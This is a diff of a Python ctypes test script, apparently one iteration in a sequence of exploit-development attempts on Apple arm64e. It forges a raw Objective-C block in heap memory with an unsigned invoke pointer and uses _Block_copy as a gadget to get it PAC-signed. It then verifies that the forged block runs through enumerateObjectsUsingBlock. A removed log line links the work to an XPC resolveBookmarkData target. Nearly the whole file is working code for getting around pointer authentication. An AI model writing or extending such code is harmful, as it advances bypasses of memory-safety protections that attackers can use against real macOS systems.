@@ -1,12 +1,12 @@
 #!/usr/bin/env python3
-"""test_hotd0g.py v11 — ptrauth sign invoke field, then ObjC invoke"""
+"""test_hotd0g.py v12 — _Block_copy re-signs invoke (PAC fix)"""
 import ctypes, os, sys, faulthandler
 
-FH = os.path.expanduser("~/Documents/v11_fh.txt")
+FH = os.path.expanduser("~/Documents/v12_fh.txt")
 try: faulthandler.enable(file=open(FH, "w"))
 except: pass
 
-MARKER = os.path.expanduser("~/Documents/v11_marker.txt")
+MARKER = os.path.expanduser("~/Documents/v12_marker.txt")
 try: os.unlink(MARKER)
 except: pass
 
@@ -17,11 +17,9 @@ def log(m):
         with open(MARKER, "a") as f: f.write(m + "\n"); f.flush()
     except: pass
 
-log("v11 start")
+log("v12 start")
 
-try: ctypes.CDLL('/usr/lib/system/libsystem_blocks.dylib')
-except: pass
-
+libblocks = ctypes.CDLL('/usr/lib/system/libsystem_blocks.dylib')
 objc = ctypes.CDLL('/usr/lib/libobjc.A.dylib')
 objc.objc_getClass.restype = ctypes.c_void_p
 objc.objc_getClass.argtypes = [ctypes.c_char_p]
@@ -45,24 +43,24 @@ libc = ctypes.CDLL('libSystem.dylib')
 libc.malloc.restype = ctypes.c_void_p
 libc.malloc.argtypes = [ctypes.c_size_t]
 
-# Try ptrauth_sign_unauthenticated
-HAS_PTRAUTH = False
 try:
-    libc.ptrauth_sign_unauthenticated.restype = ctypes.c_uint64
-    libc.ptrauth_sign_unauthenticated.argtypes = [ctypes.c_uint64, ctypes.c_int, ctypes.c_uint64]
-    HAS_PTRAUTH = True
-    log("ptrauth_sign_unauthenticated: available")
-except:
-    log("ptrauth_sign_unauthenticated: NOT available")
+    Block_copy = libblocks._Block_copy
+    Block_copy.restype = ctypes.c_void_p
+    Block_copy.argtypes = [ctypes.c_void_p]
+    log("_Block_copy available")
+except AttributeError:
+    log("FATAL: _Block_copy not available")
+    sys.exit(1)
 
-gb = to_int(objc.objc_getClass(b'__NSGlobalBlock__'))
-log("gb_cls: 0x%x" % gb)
+sb = to_int(objc.objc_getClass(b'__NSStackBlock__'))
+mb = to_int(objc.objc_getClass(b'__NSMallocBlock__'))
+log("stack_block=0x%x malloc_block=0x%x" % (sb, mb))
 
 CB = ctypes.CFUNCTYPE(None, ctypes.c_void_p, ctypes.c_void_p, ctypes.c_uint64, ctypes.c_void_p)
 fired = []
 def on_enum(blk, obj, idx, stop_ptr):
     fired.append(idx)
-    log("  CB fired idx=%d obj=0x%x" % (idx, to_int(obj)))
+    log("  CB fired idx=%d" % idx)
     if stop_ptr:
         try: ctypes.c_bool.from_address(stop_ptr).value = True
         except: pass
@@ -75,39 +73,58 @@ desc = libc.malloc(16)
 desc_addr = to_int(desc)
 ctypes.c_uint64.from_address(desc_addr).value = 0
 ctypes.c_uint64.from_address(desc_addr + 8).value = 32
+log("desc: 0x%x (reserved=0 size=32)" % desc_addr)
 
+# Raw block — flags=0 forces _Block_copy to actually copy (not early-return)
 blk = libc.malloc(32)
 blk_addr = to_int(blk)
-ctypes.c_uint64.from_address(blk_addr + 0).value = gb
-ctypes.c_uint32.from_address(blk_addr + 8).value = (1 << 28)
+ctypes.c_uint64.from_address(blk_addr).value = sb  # __NSStackBlock__ class
+ctypes.c_uint32.from_address(blk_addr + 8).value = 0  # flags: NOT global, NOT needs_free
 ctypes.c_uint32.from_address(blk_addr + 12).value = 0
-ctypes.c_uint64.from_address(blk_addr + 16).value = cb_addr
+ctypes.c_uint64.from_address(blk_addr + 16).value = cb_addr  # UNSIGNED
 ctypes.c_uint64.from_address(blk_addr + 24).value = desc_addr
-log("blk: 0x%x invoke_raw=0x%x desc=0x%x" % (blk_addr, cb_addr, desc_addr))
-
-# Sign invoke with block key, modifier = blk+16 (invoke field address)
-if HAS_PTRAUTH:
-    log("")
-    log("STAGE 0: ptrauth sign invoke (key=0, modifier=blk+16)")
-    try:
-        signed = libc.ptrauth_sign_unauthenticated(cb_addr, 0, blk_addr + 16)
-        log("  signed: 0x%x" % signed)
-        ctypes.c_uint64.from_address(blk_addr + 16).value = signed
-        log("  blk->invoke updated with signed value")
-    except Exception as e:
-        log("  EXC: %r" % (e,))
+log("raw blk: 0x%x (isa=stack_block flags=0 invoke=unsigned)" % blk_addr)
 
 log("")
-log("STAGE 1: [blk class] — verify isa still correct")
+log("STAGE 1: _Block_copy(raw) → re-signed heap block")
 try:
-    cls = send(ctypes.c_void_p, [], blk_addr, 'class')
-    cls_int = to_int(cls)
-    log("  [blk class] = 0x%x (expect 0x%x) match=%s" % (cls_int, gb, cls_int == gb))
+    signed_blk = to_int(Block_copy(blk_addr))
+    log("  signed_blk: 0x%x" % signed_blk)
+    if not signed_blk:
+        log("  FAIL: NULL")
+        sys.exit(1)
+    if signed_blk == blk_addr:
+        log("  WARN: returned same pointer (no copy happened)")
+    else:
+        log("  heap copy created at 0x%x" % signed_blk)
+    isa = ctypes.c_uint64.from_address(signed_blk).value
+    log("  signed_blk->isa = 0x%x" % isa)
+    if isa == mb:
+        log("  ✓ isa=__NSMallocBlock__ — copy + re-sign complete")
+    elif isa == sb:
+        log("  isa=__NSStackBlock__ — no copy?")
+    else:
+        log("  isa unknown (malloc_block=0x%x stack_block=0x%x)" % (mb, sb))
+    invoke_raw = ctypes.c_uint64.from_address(signed_blk + 16).value
+    log("  signed_blk->invoke = 0x%x (raw cb_addr=0x%x)" % (invoke_raw, cb_addr))
+    if invoke_raw != cb_addr:
+        log("  ✓ invoke CHANGED — PAC-signed by _Block_copy")
+    else:
+        log("  invoke unchanged — maybe not arm64e PAC sign")
+except Exception as e:
+    log("  EXC: %r" % (e,))
+    sys.exit(1)
+
+log("")
+log("STAGE 2: [signed_blk class] — verify ObjC sees valid block")
+try:
+    cls = send(ctypes.c_void_p, [], signed_blk, 'class')
+    log("  class = 0x%x (expect __NSMallocBlock__ = 0x%x)" % (to_int(cls), mb))
 except Exception as e:
     log("  EXC: %r" % (e,))
 
 log("")
-log("STAGE 2: enumerateObjectsUsingBlock (ObjC invoke)")
+log("STAGE 3: enumerateObjectsUsingBlock with signed_blk")
 try:
     NSMutableArray = objc.objc_getClass(b'NSMutableArray')
     NSNumber = objc.objc_getClass(b'NSNumber')
@@ -117,14 +134,14 @@ try:
         send(None, [ctypes.c_void_p], ma, 'addObject:', n)
 
     fired.clear()
-    send(None, [ctypes.c_void_p], ma, 'enumerateObjectsUsingBlock:', blk_addr)
+    send(None, [ctypes.c_void_p], ma, 'enumerateObjectsUsingBlock:', signed_blk)
     log("  fired=%d (expect 3)" % len(fired))
     if len(fired) > 0:
-        log("  ✓✓✓ BLOCK INVOKE WORKS — ready for XPC resolveBookmarkData")
+        log("  ★★★ BLOCK WORKS via _Block_copy")
     else:
-        log("  ✗ fired=0 — block not invoked (PAC modifier mismatch?)")
+        log("  fired=0 — block object created but not invoked?")
 except Exception as e:
     log("  EXC: %r" % (e,))
 
 log("")
-log("v11 done")
+log("v12 done")
